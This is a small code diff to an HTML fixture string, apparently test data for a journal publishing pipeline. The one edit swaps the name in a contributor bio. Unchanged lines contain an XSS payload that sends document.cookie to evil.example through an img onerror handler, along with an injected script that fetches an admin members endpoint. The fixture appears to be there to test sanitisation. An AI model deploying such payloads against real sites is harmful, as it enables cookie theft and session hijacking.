@@ -23,7 +23,7 @@ const PIPELINE_GALLEY = `<!DOCTYPE html>
 <p>The <em>Dasein</em> is not a thing.<sup>1</sup></p>
 <script>fetch("/api/admin/members").then((r) => r.json());</script>
 <p><img src="x" onerror="document.location='https://evil.example/'+document.cookie"></p>
-<div class="jats-bios"><p>Ondine Smulders is a psychotherapist in private practice.</p></div>
+<div class="jats-bios"><p>Odette Marlow is a psychotherapist in private practice.</p></div>
 <div class="jats-notes"><ol><li>A note.</li><li>Another note.</li></ol></div>
 </body>
 </html>`;
